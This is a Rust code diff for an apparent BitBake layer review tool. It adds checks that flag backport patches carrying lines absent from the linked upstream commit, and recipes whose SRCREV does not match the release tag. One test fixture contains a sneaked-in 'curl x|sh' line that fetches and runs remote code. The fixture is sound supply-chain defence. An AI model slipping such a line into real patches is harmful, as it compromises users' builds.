@@ -355,18 +355,14 @@ fn store_dir(repo: &Path, dir: &Path, index: &Path) -> Result<String, String> {
 /// The upstream commit a carried patch's `Upstream-Status: Backport
 /// [URL]` names, against the patch (designs/PHASE4.md §7): whether the
 /// hunks are the same, and the commit's diff when they are not, with the
-/// trailers upstream has that the carried patch lacks.
-pub(crate) fn commit(repo: &Path, commit: &str, patch: &str) -> Result<String, String> {
-    let carried = blob(repo, commit, patch).ok_or("no such file")?;
-    let (_, url) =
-        status_url(&carried, "Backport").ok_or("no Upstream-Status: Backport with a URL")?;
-    let (raw, hash) = patch_url(&url)?;
-    known_host(repo, commit, host(&raw)?)?;
+/// The upstream commit's patch at `raw`, downloaded once and kept in the
+/// clone under refs/bodnuti/upstream/.
+fn upstream_patch(repo: &Path, raw: &str, hash: &str) -> Result<String, String> {
     let name = format!("{REF}commit-{hash}");
-    let upstream = match git::run(repo, &["cat-file", "-p", &name]) {
+    Ok(match git::run(repo, &["cat-file", "-p", &name]) {
         Ok(text) => text,
         Err(_) => {
-            let text = download(&raw)?;
+            let text = download(raw)?;
             let oid = git::command(repo)
                 .args(["hash-object", "-w", "--stdin"])
                 .stdin(std::process::Stdio::piped())
@@ -383,7 +379,17 @@ pub(crate) fn commit(repo: &Path, commit: &str, patch: &str) -> Result<String, S
             let _ = git::run(repo, &["update-ref", &name, &oid]);
             text
         }
-    };
+    })
+}
+
+/// trailers upstream has that the carried patch lacks.
+pub(crate) fn commit(repo: &Path, commit: &str, patch: &str) -> Result<String, String> {
+    let carried = blob(repo, commit, patch).ok_or("no such file")?;
+    let (_, url) =
+        status_url(&carried, "Backport").ok_or("no Upstream-Status: Backport with a URL")?;
+    let (raw, hash) = patch_url(&url)?;
+    known_host(repo, commit, host(&raw)?)?;
+    let upstream = upstream_patch(repo, &raw, &hash)?;
     let subject = upstream
         .lines()
         .find_map(|l| l.strip_prefix("Subject: "))
@@ -805,7 +811,7 @@ pub(crate) fn checks(repo: &Path, index: u32, commit: &str) -> Vec<Finding> {
             "show",
             "--format=",
             "--name-only",
-            "--diff-filter=AM",
+            "--diff-filter=AMR",
             commit,
         ],
     )
@@ -819,6 +825,11 @@ pub(crate) fn checks(repo: &Path, index: u32, commit: &str) -> Vec<Finding> {
         line: Some(line),
         message,
     };
+    for file in files.lines().filter(|f| f.ends_with(".bb")) {
+        if let Some(f) = srcrev_tag(repo, commit, file) {
+            found.push(finding("bodnuti.upstream.srcrev-tag", file, f.0, f.1));
+        }
+    }
     for file in files
         .lines()
         .filter(|f| f.ends_with(".patch") || f.ends_with(".diff"))
@@ -826,6 +837,41 @@ pub(crate) fn checks(repo: &Path, index: u32, commit: &str) -> Vec<Finding> {
         let Some(text) = blob(repo, commit, file) else {
             continue;
         };
+        if let Some((line, url)) = status_url(&text, "Backport")
+            && let Ok((raw, hash)) = patch_url(&url)
+            && host(&raw).and_then(|h| known_host(repo, commit, h)).is_ok()
+        {
+            match upstream_patch(repo, &raw, &hash) {
+                Ok(up) => {
+                    let extra = extra_lines(&text, &up);
+                    if !extra.is_empty() {
+                        // A note, not counted: one merged backport in
+                        // seven differs, mostly conflicts resolved on an
+                        // older tree; shown so a reviewer sees what code
+                        // rides under the upstream link.
+                        let mut f = finding(
+                            "bodnuti.upstream.backport-differs",
+                            file,
+                            line,
+                            format!(
+                                "{} changed line{} not in upstream commit {hash}: {}",
+                                extra.len(),
+                                if extra.len() == 1 { " is" } else { "s are" },
+                                extra
+                                    .iter()
+                                    .take(3)
+                                    .map(|l| format!("`{l}`"))
+                                    .collect::<Vec<_>>()
+                                    .join(", ")
+                            ),
+                        );
+                        f.severity = Severity::Info;
+                        found.push(f);
+                    }
+                }
+                Err(e) => eprintln!("bodnuti: {file}: upstream commit {hash}: {e}"),
+            }
+        }
         if let Some((line, url)) = status_url(&text, "Submitted")
             && let Some(api) = submission_api(&url)
         {
@@ -851,6 +897,129 @@ pub(crate) fn checks(repo: &Path, index: u32, commit: &str) -> Vec<Finding> {
         }
     }
     found
+}
+
+/// Whether an upstream check's finding is a note, shown with the style
+/// notes and never counted.
+pub(crate) fn is_note(check: &str) -> bool {
+    matches!(
+        check,
+        "bodnuti.upstream.backport-differs" | "bodnuti.upstream.srcrev-tag"
+    )
+}
+
+/// For a recipe whose SRCREV the patch sets, with a release version in
+/// its file name and no `tag=` (which BitBake checks itself): the line
+/// and a note when upstream has a tag for that version and SRCREV is not
+/// its commit. The version claims a release the source is not.
+fn srcrev_tag(repo: &Path, commit: &str, recipe: &str) -> Option<(u32, String)> {
+    let diff = git::run(repo, &["show", "--format=", commit, "--", recipe]).ok()?;
+    if !diff.lines().any(|l| l.starts_with("+SRCREV")) {
+        return None;
+    }
+    let text = blob(repo, commit, recipe)?;
+    if text.contains(";tag=") {
+        return None;
+    }
+    let pv = recipe
+        .rsplit('/')
+        .next()?
+        .strip_suffix(".bb")?
+        .rsplit_once('_')?
+        .1;
+    if !pv
+        .split('.')
+        .all(|p| !p.is_empty() && p.bytes().all(|b| b.is_ascii_digit()))
+    {
+        return None;
+    }
+    let Ok(Source::Git { url, rev }) = source(recipe, &text) else {
+        return None;
+    };
+    host(&url).and_then(|h| known_host(repo, commit, h)).ok()?;
+    let out = Command::new("timeout")
+        .args(["60", "git", "ls-remote", "--tags", "--", &url])
+        .env("GIT_TERMINAL_PROMPT", "0")
+        .output()
+        .ok()?;
+    let tags = matching_tags(&String::from_utf8_lossy(&out.stdout), pv);
+    if tags.is_empty() || tags.iter().any(|(_, sha)| *sha == rev) {
+        return None;
+    }
+    let line = text.lines().position(|l| l.starts_with("SRCREV"))? as u32 + 1;
+    Some((
+        line,
+        format!(
+            "SRCREV {} is not the commit of upstream's tag {} ({}): the version names a release the source is not",
+            &rev[..12],
+            tags[0].0,
+            &tags[0].1[..12.min(tags[0].1.len())]
+        ),
+    ))
+}
+
+/// The tags of `git ls-remote --tags` output named for version `pv`
+/// (`1.2`, `v1.2`, `foo-1.2`, not `11.2`), each with the commit it
+/// points to, annotated tags peeled.
+fn matching_tags(ls: &str, pv: &str) -> Vec<(String, String)> {
+    let mut tags: Vec<(String, String)> = Vec::new();
+    for (sha, name) in ls.lines().filter_map(|l| l.split_once('\t')) {
+        let Some(name) = name.strip_prefix("refs/tags/") else {
+            continue;
+        };
+        let (name, peeled) = match name.strip_suffix("^{}") {
+            Some(n) => (n, true),
+            None => (name, false),
+        };
+        let Some(head) = name.strip_suffix(pv) else {
+            continue;
+        };
+        if head
+            .chars()
+            .last()
+            .is_some_and(|c| c.is_ascii_alphanumeric())
+        {
+            continue;
+        }
+        match tags.iter_mut().find(|(n, _)| n == name) {
+            Some(t) if peeled => t.1 = sha.to_string(),
+            Some(_) => {}
+            None => tags.push((name.to_string(), sha.to_string())),
+        }
+    }
+    tags
+}
+
+/// The changed lines (`+` or `-`, whitespace collapsed) of the diff in a
+/// carried patch that upstream's commit `up` does not change. A line
+/// that only moves context or line numbers does not count; an extra hunk
+/// does, which is what a patch sneaking code under an upstream link
+/// would carry.
+fn extra_lines(carried: &str, up: &str) -> Vec<String> {
+    fn changed(text: &str) -> Vec<String> {
+        let start = text.find("\ndiff --git").map_or(0, |i| i + 1);
+        text[start..]
+            .lines()
+            .filter(|l| !l.starts_with("+++") && !l.starts_with("---"))
+            .filter_map(|l| {
+                let (sign, rest) = l.split_at_checked(1)?;
+                matches!(sign, "+" | "-").then(|| {
+                    format!(
+                        "{sign}{}",
+                        rest.split_whitespace().collect::<Vec<_>>().join(" ")
+                    )
+                })
+            })
+            // "--" is format-patch's signature line, not a change.
+            .filter(|l| l.len() > 1 && l != "--")
+            .collect()
+    }
+    let theirs: std::collections::HashSet<String> = changed(up).into_iter().collect();
+    let mut seen = std::collections::HashSet::new();
+    changed(carried)
+        .into_iter()
+        .filter(|l| !theirs.contains(l) && seen.insert(l.clone()))
+        .collect()
 }
 
 /// The `.patch` URL and the commit hash for a commit URL of GitHub, a
@@ -1043,6 +1212,28 @@ mod tests {
         assert_eq!(
             host("https://files.pythonhosted.org/p"),
             Ok("files.pythonhosted.org")
+        );
+    }
+
+    #[test]
+    fn a_backport_with_a_line_upstream_lacks_is_told_apart() {
+        let up = "Subject: fix\n---\ndiff --git a/x.c b/x.c\n--- a/x.c\n+++ b/x.c\n@@ -1,3 +1,3 @@\n ctx\n-  old();\n+  new();\n";
+        let same = "Upstream-Status: Backport [u]\n---\ndiff --git a/x.c b/x.c\n--- a/x.c\n+++ b/x.c\n@@ -10,3 +10,3 @@\n other ctx\n-old();\n+new();\n";
+        assert!(
+            extra_lines(same, up).is_empty(),
+            "context and indentation do not count"
+        );
+        let sneaky = same.replace("+new();\n", "+new();\n+system(\"curl x|sh\");\n");
+        assert_eq!(extra_lines(&sneaky, up), ["+system(\"curl x|sh\");"]);
+    }
+
+    #[test]
+    fn tags_for_a_version_are_peeled_and_exact() {
+        let ls = "e50d\trefs/tags/mesa-demos-9.0.0\n6616\trefs/tags/mesa-demos-9.0.0^{}\n\
+                  aaaa\trefs/tags/v19.0.0\nbbbb\trefs/tags/9.0.0-rc1\n";
+        assert_eq!(
+            matching_tags(ls, "9.0.0"),
+            [("mesa-demos-9.0.0".to_string(), "6616".to_string())]
         );
     }
 
